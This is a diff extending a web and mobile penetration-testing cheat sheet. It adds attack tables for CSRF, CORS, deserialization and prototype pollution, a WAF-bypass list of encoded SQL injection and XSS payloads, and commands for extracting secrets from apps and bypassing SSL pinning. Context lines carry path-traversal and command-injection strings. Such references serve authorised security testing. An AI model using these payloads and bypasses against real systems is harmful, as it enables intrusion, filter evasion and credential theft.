@@ -36,6 +36,10 @@ RECON → ENUM → MAP → TEST → REPORT
 | **Path Traversal** | File param | `../../etc/passwd` | File read | dotdotpwn, LFImap, ffuf |
 | **JWT Attack** | Decode token | `alg: none` or brute secret | Auth bypass | jwt_tool, hashcat, Burp JWT Editor |
 | **RCE** | OS exec reachable | `; id` `| id` `$(id)` | Full compromise | commix, ysoserial, Metasploit |
+| **CSRF** | State-change request, no token | HTML auto-submit form | Unwanted actions as victim | Burp CSRF PoC generator |
+| **CORS** | Arbitrary Origin reflected + credentials | JS cross-origin fetch with victim session | Read authenticated responses | corsy, Burp Repeater |
+| **Deserialization** | Serialized object in cookie/body | ysoserial gadget chain | RCE, auth bypass | ysoserial, PHPGGC, interactsh |
+| **Proto. Pollution** | `__proto__` in JSON accepted | `{"__proto__":{"admin":true}}` | Privilege escalation, RCE | ppfuzz, Burp Repeater |
 
 ---
 
@@ -156,6 +160,10 @@ hashcat -a 0 -m 16500 <token> rockyou.txt
 | **Path Traversal** | dotdotpwn, LFImap, Nuclei | LFImap auto-exploit, log poisoning → RCE | ffuf traversal wordlist |
 | **Auth / JWT** | jwt_tool (decode + tamper) | hashcat (secret brute), Burp JWT Editor | Auth Analyzer, Hydra (login) |
 | **RCE** | commix, Nuclei CVE templates | ysoserial (Java), PHPGGC (PHP), Metasploit | weevely (web shell C2) |
+| **CSRF** | Burp Scanner, Nuclei | Burp CSRF PoC generator | Check SameSite cookie attribute |
+| **CORS** | corsy, Nuclei | Manual JS fetch PoC | Burp Repeater (Origin header swap) |
+| **Deserialization** | Nuclei, Burp Deserial. Scanner | ysoserial, PHPGGC | interactsh (OOB blind detection) |
+| **Proto. Pollution** | ppfuzz, Nuclei | Manual `__proto__` / `constructor.prototype` | Burp (JSON body tampering) |
 
 ## Essential Tools (by Phase)
 
@@ -166,6 +174,45 @@ Fuzzing:    ffuf, feroxbuster, wfuzz
 Scanning:   nuclei, nikto
 OOB:        interactsh, Burp Collaborator
 Wordlists:  SecLists (github.com/danielmiessler/SecLists)
+```
+
+---
+
+## WAF Bypass Quick Reference
+
+```
+Encoding:        '  →  %27  →  %2527  →  \x27
+Whitespace:      space → /**/ → %09 → %0a
+Case mix:        UNION → uNiOn → Un/**/Ion
+SQLi comments:   UNION/**/SELECT  or  /*!UNION*//*!SELECT*/
+XSS no-script:   <img src=x onerror=alert`1`>
+XSS encoded:     <img src=x onerror=&#97;&#108;&#101;&#114;&#116;(1)>
+XSS base64:      <script>eval(atob('YWxlcnQoMSk='))</script>
+IP bypass hdrs:  X-Forwarded-For: 127.0.0.1
+sqlmap tamper:   --tamper=space2comment,between,randomcase,charencode
+```
+
+## Mobile Testing Quick Reference
+
+```bash
+# Android — decompile + grep secrets
+apktool d target.apk -o out/
+grep -r "api_key\|secret\|http://" out/
+
+# Android — bypass SSL pinning (easiest)
+apk-mitm target.apk && adb install target-patched.apk
+
+# Android — runtime hook with Frida
+frida -U -f com.target.app -l ssl-pinning-bypass.js
+
+# iOS — dump IPA from device
+frida-ios-dump com.target.app
+
+# iOS — inspect plist for hardcoded keys
+plutil -p Payload/App.app/Info.plist | grep -i "key\|secret\|http"
+
+# Both — intercept via Burp proxy (set on device Wi-Fi)
+# Install Burp CA cert: Settings → General → About → Cert Trust
 ```
 
 ---
